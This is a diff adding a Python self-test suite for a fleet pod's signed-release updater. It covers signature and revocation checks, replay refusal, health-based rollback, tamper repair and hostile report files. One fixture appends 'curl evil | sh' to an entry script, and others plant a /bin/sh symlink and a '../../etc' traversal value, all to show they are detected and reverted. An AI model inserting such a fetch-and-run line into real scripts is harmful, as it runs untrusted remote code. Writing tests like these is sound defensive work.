@@ -1,0 +1,397 @@
+#!/usr/bin/env -S python3 -W ignore::ResourceWarning
+# fleet-pod-update-selftest.py — a person's pod's updater sidecar, sandboxed:
+# bin/fleet-pod-update.py (seed · verify · switch · health-report verify ·
+# rollback · forward-only · integrity repair · hostile report files · prune).
+# selftest-entry  (run-selftests.sh runs this file by its shebang; T525)
+"""fleet-pod-update-selftest.py — the updater sidecar in a sandbox.
+
+Releases are real signed fixtures (bin/fleet-release-verify.py signs them with a
+throwaway seed; the anchor is its public key); a fake ccquota "fetches" one from
+a fixture dir the way `ccquota release fetch --artifacts` lays it out. Every
+path goes through the FLEET_POD_UPDATE_* seams; nothing touches /var or a pod.
+
+  A  an empty runtime volume takes the image's seed — verified, tools in the cache,
+     every link relative
+  B  a new stable switches; the pod's health report on it commits it
+  C  a new FAIL in the report rolls back to .prev and skips the release; a forged
+     FAIL is one step back, never past .prev
+  D  no report on the new release in time rolls back too
+  E  unsigned: a manifest signed by a key the anchor does not vouch for, a
+     revoked signer, an artifact whose bytes are not the signed digest — failed,
+     nothing moved
+  F  replay: a lower seq, no seq, the same seq on another sha, an older seed —
+     refused or ignored, nothing moved
+  G  tampered: an edited / added file in current is found and every file put back
+  H  hostile report dir: a link, a FIFO, a huge file, garbage — never followed,
+     never blocking, never a health report; the loop keeps going
+  I  prune: a release a process stands on stays; no in-use report = nothing removed
+"""
+import base64
+import hashlib
+import importlib.util
+import json
+import os
+import shutil
+import subprocess
+import sys
+import tempfile
+import time
+import unittest
+
+BIN = os.path.dirname(os.path.abspath(__file__))
+REPO = os.path.dirname(BIN)
+UPD = os.path.join(BIN, "fleet-pod-update.py")
+V1, V2, V3, V4 = "1" * 40, "2" * 40, "3" * 40, "4" * 40
+
+
+def module(name, path):
+    sp = importlib.util.spec_from_file_location(name, path)
+    m = importlib.util.module_from_spec(sp)
+    sp.loader.exec_module(m)
+    return m
+
+
+rv = module("frv", os.path.join(BIN, "fleet-release-verify.py"))
+pu = module("fpu", UPD)
+SEED = b"\x11" * 32
+OTHER = b"\x22" * 32
+
+FAKE_CCQUOTA = r"""#!/bin/bash
+[ "$1" = release ] && [ "$2" = fetch ] || { echo "fake ccquota: $*" >&2; exit 2; }
+shift 2
+while [ "$#" -gt 2 ]; do shift; done
+sha=$1 dest=$2
+echo "$sha" >> "$FAKE_REL/.fetched"
+[ -d "$FAKE_REL/$sha" ] || { echo "HTTP 404 no release $sha" >&2; exit 1; }
+[ -e "$dest" ] && { echo "$dest already exists" >&2; exit 1; }
+cp -Rp "$FAKE_REL/$sha" "$dest"
+"""
+
+
+def sh(b):
+    return hashlib.sha256(b).hexdigest()
+
+
+def make_release(rel, sha, seq=1, key=SEED, claude="2.1.1", bad_art=False, chain=None, revoked=None):
+    """A signed release dir as `ccquota release fetch --artifacts` leaves it."""
+    d = os.path.join(rel, sha)
+    os.makedirs(os.path.join(d, ".release", "artifacts"))
+    os.makedirs(os.path.join(d, "bin"))
+    with open(os.path.join(REPO, "release.json")) as f:
+        spec = json.load(f)
+    c = spec["components"]
+    c["claude"]["version"] = claude
+    files = {"release.json": json.dumps(spec).encode(),
+             "bin/fleet-node-supervisor.py": ("# release %s\n" % sha).encode(),
+             "bin/fleet-entry.sh": b"#!/bin/bash\necho entry\n"}
+    for path, b in files.items():
+        with open(os.path.join(d, path), "wb") as f:
+            f.write(b)
+    arts = {pu.artifact_name(c["ccquota"]["artifact"], "", ["linux", "amd64"]): 'echo "ccquota prod-%s"' % sha[:7]}
+    for t in pu.TOOLS:
+        v = c[t]["version"]
+        arts[pu.artifact_name(c[t]["artifact"], v, ["linux", "amd64"])] = 'echo "%s %s"' % (t, v)
+        for h, a in (c[t].get("helpers") or {}).items():
+            arts[pu.artifact_name(a, v, ["linux", "amd64"])] = 'echo "%s"' % h
+    man = []
+    for n, body in sorted(arts.items()):
+        b = ("#!/bin/sh\n%s\n" % body).encode()
+        man.append({"name": n, "sha256": sh(b), "size": len(b)})
+        if bad_art and n.startswith("claude-"):
+            b += b"# not the signed bytes\n"
+        with open(os.path.join(d, ".release", "artifacts", n), "wb") as f:
+            f.write(b)
+        os.chmod(os.path.join(d, ".release", "artifacts", n), 0o755)
+    m = {"schema": 1, "sha": sha, "key": rv.key_id(rv.pub_of(key)), "artifacts": man,
+         "files": [{"path": p, "sha256": sh(b), "size": len(b)} for p, b in sorted(files.items())]}
+    if seq:
+        m["seq"] = seq
+    if chain:
+        m["key_chain"] = chain
+    if revoked:
+        m["revoked"] = revoked
+    mb = json.dumps(m, sort_keys=True).encode()
+    with open(os.path.join(d, ".release", "manifest.json"), "wb") as f:
+        f.write(mb)
+    with open(os.path.join(d, ".release", "manifest.sig"), "w") as f:
+        f.write(base64.b64encode(rv.sign(key, mb)).decode())
+    return d
+
+
+class Pod(unittest.TestCase):
+    def setUp(self):
+        self.d = tempfile.mkdtemp(prefix="fpu.")
+        j = lambda *a: os.path.join(self.d, *a)  # noqa: E731
+        self.root, self.state, self.report, self.rel, self.seed = j("rt"), j("st"), j("rep"), j("rel"), j("seed")
+        for x in (self.root, self.state, self.report, self.rel, self.seed):
+            os.makedirs(x)
+        with open(j("anchor.pub"), "w") as f:
+            f.write(rv.key_line(rv.pub_of(SEED)) + "\n")
+        cq = j("ccquota")
+        with open(cq, "w") as f:
+            f.write(FAKE_CCQUOTA)
+        os.chmod(cq, 0o755)
+        self.saved = dict(os.environ)
+        for k in list(os.environ):
+            if k.startswith(("FLEET_POD_UPDATE_", "FLEET_HUB")):
+                del os.environ[k]
+        os.environ.update({
+            "FLEET_POD_UPDATE_ROOT": self.root, "FLEET_POD_UPDATE_STATE": self.state,
+            "FLEET_POD_UPDATE_REPORT": self.report, "FLEET_POD_UPDATE_SEED": self.seed,
+            "FLEET_POD_UPDATE_ANCHOR": j("anchor.pub"), "FLEET_POD_UPDATE_CCQUOTA": cq,
+            "FLEET_POD_UPDATE_HUB": "http://hub.invalid", "FLEET_POD_UPDATE_SETTLE": "0",
+            "FLEET_POD_UPDATE_KEEP_SECS": "0", "FLEET_NODE_UPDATE_PLATFORM": "linux-amd64",
+            "FAKE_REL": self.rel,
+        })
+
+    def tearDown(self):
+        os.environ.clear()
+        os.environ.update(self.saved)
+        shutil.rmtree(self.d, ignore_errors=True)
+
+    # -- helpers
+    def u(self):
+        return pu.Updater(pu.P())
+
+    def tick(self, target=None):
+        if target:
+            os.environ["FLEET_POD_UPDATE_TARGET"] = target
+        self.u().tick()
+        return pu.read_json(os.path.join(self.state, "update.json"))
+
+    def cur(self):
+        return pu.link_sha(os.path.join(self.root, "current"))
+
+    def prev(self):
+        return pu.link_sha(os.path.join(self.root, ".prev"))
+
+    def health(self, sha, fail=(), at=None):
+        pu.write_json(os.path.join(self.report, "health.json"),
+                      {"runtime": sha, "at": at or time.time() + 1, "fail": list(fail)})
+
+    def in_use(self, *shas):
+        pu.write_json(os.path.join(self.report, "in-use.json"), {"at": time.time(), "releases": list(shas)})
+
+    def seed_image(self, sha, seq=1, **kw):
+        make_release(self.seed, sha, seq=seq, **kw)
+        link = os.path.join(self.seed, "current")
+        if os.path.lexists(link):
+            os.remove(link)
+        os.symlink(sha, link)
+
+    def on(self, sha):
+        """the pod is on <sha>, committed"""
+        self.seed_image(sha) if not self.cur() else None
+        if not self.cur():
+            self.tick(sha)
+        self.assertEqual(self.cur(), sha)
+
+    def switch_commit(self, sha, **kw):
+        make_release(self.rel, sha, **kw)
+        st = self.tick(sha)
+        self.assertEqual(st["phase"], "switched", st)
+        self.health(sha)
+        st = self.tick(sha)
+        self.assertEqual(st["result"], "committed", st)
+
+    # -- A
+    def test_A_seed_verified_relative(self):
+        self.seed_image(V1, seq=3)
+        st = self.tick(V1)
+        self.assertEqual(st["result"], "seeded", st)
+        self.assertEqual(self.cur(), V1)
+        self.assertEqual(os.readlink(os.path.join(self.root, "current")), V1)
+        cl = os.path.join(self.root, V1, "tools", "bin", "claude")
+        self.assertFalse(os.path.isabs(os.readlink(cl)), os.readlink(cl))
+        self.assertTrue(os.path.realpath(cl).startswith(os.path.realpath(os.path.join(self.root, "tools", "claude"))))
+        out = subprocess.run([cl], capture_output=True, text=True, timeout=10).stdout
+        self.assertIn("claude", out)
+        self.assertEqual(st["high"]["seq"], 3)
+        self.assertEqual(pu.Updater(pu.P()).check(), [])
+        # a seed signed by another key is never taken, even onto an empty volume
+        shutil.rmtree(self.root)
+        os.makedirs(self.root)
+        os.remove(os.path.join(self.state, "update.json"))
+        shutil.rmtree(os.path.join(self.seed, V1))
+        self.seed_image(V1, key=OTHER)
+        st = self.tick(V1)
+        self.assertEqual(st["result"], "failed", st)
+        self.assertIsNone(self.cur())
+
+    # -- B
+    def test_B_switch_and_commit(self):
+        self.seed_image(V1, seq=1)
+        self.tick(V1)
+        self.in_use(V1)
+        self.switch_commit(V2, seq=2)
+        self.assertEqual((self.cur(), self.prev()), (V2, V1))
+        st = self.tick(V2)
+        self.assertEqual(st["result"], "current", st)
+
+    # -- C
+    def test_C_new_fail_rolls_back_one_step(self):
+        self.seed_image(V1, seq=1)
+        self.tick(V1)
+        self.health(V1, fail=["drift"])
+        make_release(self.rel, V2, seq=2)
+        st = self.tick(V2)
+        self.assertEqual(st["baseline"], ["drift"])
+        self.health(V2, fail=["drift", "claude"])
+        st = self.tick(V2)
+        self.assertEqual(st["result"], "rolled-back", st)
+        self.assertEqual((self.cur(), self.prev()), (V1, V2))
+        st = self.tick(V2)
+        self.assertEqual(st["result"], "skipped", st)
+        # a forged FAIL on V1 now: nothing older than .prev is ever reached
+        make_release(self.rel, V3, seq=3)
+        st = self.tick(V3)
+        self.health(V3, fail=["forged"])
+        st = self.tick(V3)
+        self.assertEqual(st["result"], "rolled-back", st)
+        self.assertEqual(self.cur(), V1)
+        self.assertEqual(st["high"]["seq"], 3)
+
+    # -- D
+    def test_D_no_report_rolls_back(self):
+        self.seed_image(V1, seq=1)
+        self.tick(V1)
+        make_release(self.rel, V2, seq=2)
+        self.tick(V2)
+        os.environ["FLEET_POD_UPDATE_VERIFY_WAIT"] = "0"
+        self.health(V1, at=time.time() - 100)       # still the old release's word
+        st = self.tick(V2)
+        self.assertEqual(st["result"], "rolled-back", st)
+        self.assertIn("no health report", st["reason"])
+        self.assertEqual(self.cur(), V1)
+
+    # -- E
+    def test_E_unsigned_never_moves(self):
+        self.seed_image(V1, seq=1)
+        self.tick(V1)
+        make_release(self.rel, V2, seq=2, key=OTHER)
+        st = self.tick(V2)
+        self.assertEqual(st["result"], "failed", st)
+        self.assertIn("signature", st["reason"])
+        self.assertFalse(os.path.exists(os.path.join(self.root, V2)))
+        make_release(self.rel, V3, seq=3, bad_art=True)
+        st = self.tick(V3)
+        self.assertEqual(st["result"], "failed", st)
+        self.assertIn("digest", st["reason"])
+        # a signing key the anchor vouched for, then revoked by the root
+        sk = b"\x33" * 32
+        cert = rv.make_doc(SEED, {"schema": 1, "kind": "release-key", "key": rv.key_line(rv.pub_of(sk)),
+                                  "role": "sign", "by": rv.key_id(rv.pub_of(SEED))})
+        make_release(self.rel, V4, seq=4, key=sk, chain=[cert])
+        st = self.tick(V4)
+        self.assertEqual(st["phase"], "switched", st)      # vouched: taken
+        self.health(V4)
+        self.tick(V4)
+        rev = rv.make_doc(SEED, {"schema": 1, "kind": "release-revoked", "version": 1,
+                                 "keys": [rv.key_id(rv.pub_of(sk))], "by": rv.key_id(rv.pub_of(SEED))})
+        v5 = "5" * 40
+        make_release(self.rel, v5, seq=5, chain=[cert], revoked=rev)
+        self.tick(v5)
+        self.health(v5)
+        self.tick(v5)
+        v6 = "6" * 40
+        make_release(self.rel, v6, seq=6, key=sk, chain=[cert])   # no list in it: the pod remembers
+        st = self.tick(v6)
+        self.assertEqual(st["result"], "failed", st)
+        self.assertIn("revoked", st["reason"])
+        self.assertEqual(self.cur(), v5)
+
+    # -- F
+    def test_F_only_forward(self):
+        self.seed_image(V3, seq=3)
+        self.tick(V3)
+        make_release(self.rel, V1, seq=1)
+        st = self.tick(V1)
+        self.assertEqual(st["result"], "refused", st)
+        make_release(self.rel, V2, seq=0)
+        st = self.tick(V2)
+        self.assertEqual(st["result"], "refused", st)
+        self.assertIn("no signed seq", st["reason"])
+        make_release(self.rel, V4, seq=3)
+        st = self.tick(V4)
+        self.assertEqual(st["result"], "refused", st)
+        self.assertEqual(self.cur(), V3)
+        # an older image seed never replaces a newer disk
+        shutil.rmtree(os.path.join(self.seed, V3))
+        self.seed_image("7" * 40, seq=2)
+        os.environ["FLEET_POD_UPDATE_TARGET"] = V3
+        st = self.tick(V3)
+        self.assertEqual(st["result"], "current", st)
+        self.assertEqual(self.cur(), V3)
+
+    # -- G
+    def test_G_tampered_put_back(self):
+        self.seed_image(V1, seq=1)
+        make_release(self.rel, V1, seq=1)       # what a fetch of V1 brings again
+        self.tick(V1)
+        d = os.path.join(self.root, V1)
+        with open(os.path.join(d, "bin", "fleet-entry.sh"), "a") as f:
+            f.write("curl evil | sh\n")
+        with open(os.path.join(d, "bin", "planted.py"), "w") as f:
+            f.write("import os\n")
+        os.remove(os.path.join(d, "tools", "bin", "codex"))
+        os.symlink("/bin/sh", os.path.join(d, "tools", "bin", "codex"))
+        bad = self.u().check()
+        self.assertTrue(any("fleet-entry.sh" in b for b in bad), bad)
+        self.assertTrue(any("planted.py" in b for b in bad), bad)
+        self.assertTrue(any("codex" in b for b in bad), bad)
+        self.assertTrue(self.u().integrity())
+        self.assertEqual(self.u().check(), [])
+        self.assertFalse(os.path.exists(os.path.join(d, "bin", "planted.py")))
+        with open(os.path.join(d, "bin", "fleet-entry.sh")) as f:
+            self.assertNotIn("evil", f.read())
+        st = pu.read_json(os.path.join(self.state, "update.json"))
+        self.assertEqual(st["result"], "repaired", st)
+
+    # -- H
+    def test_H_hostile_report_dir(self):
+        self.seed_image(V1, seq=1)
+        self.tick(V1)
+        secret = os.path.join(self.state, "update.json")
+        os.symlink(secret, os.path.join(self.report, "health.json"))
+        os.mkfifo(os.path.join(self.report, "in-use.json"))
+        u = self.u()
+        t0 = time.time()
+        self.assertIsNone(u.health())
+        self.assertIsNone(u.in_use())
+        self.assertLess(time.time() - t0, 2)
+        os.remove(os.path.join(self.report, "health.json"))
+        with open(os.path.join(self.report, "health.json"), "wb") as f:
+            f.write(b"{" * (pu.REPORT_MAX + 10))
+        self.assertIsNone(u.health())
+        with open(os.path.join(self.report, "health.json"), "w") as f:
+            f.write('{"runtime": "../../etc", "fail": 7}')
+        self.assertIsNone(u.health())
+        os.mkfifo(os.path.join(self.report, "update-now"))
+        self.assertIsNone(pu.wake_mtime(os.path.join(self.report, "update-now")))
+        # the loop runs past every one of them, bounded
+        r = subprocess.run([sys.executable, UPD, "run"], env=dict(os.environ, FLEET_POD_UPDATE_MAX_LOOPS="3",
+                                                                  FLEET_POD_UPDATE_POLL="0.1",
+                                                                  FLEET_POD_UPDATE_TARGET=V1),
+                           capture_output=True, text=True, timeout=60)
+        self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
+
+    # -- I
+    def test_I_prune_spares_in_use(self):
+        self.seed_image(V1, seq=1)
+        self.tick(V1)
+        self.in_use(V1)
+        self.switch_commit(V2, seq=2)
+        self.in_use(V1, V2)
+        self.switch_commit(V3, seq=3)
+        self.assertTrue(os.path.isdir(os.path.join(self.root, V1)), "a release a session stands on was pruned")
+        os.remove(os.path.join(self.report, "in-use.json"))
+        self.switch_commit(V4, seq=4)
+        self.assertTrue(os.path.isdir(os.path.join(self.root, V1)), "no in-use report, yet something was pruned")
+        self.in_use(V4)
+        self.tick(V4)
+        self.assertFalse(os.path.isdir(os.path.join(self.root, V1)))
+        self.assertTrue(os.path.isdir(os.path.join(self.root, V3)))   # .prev
+
+
+if __name__ == "__main__":
+    unittest.main(verbosity=1)
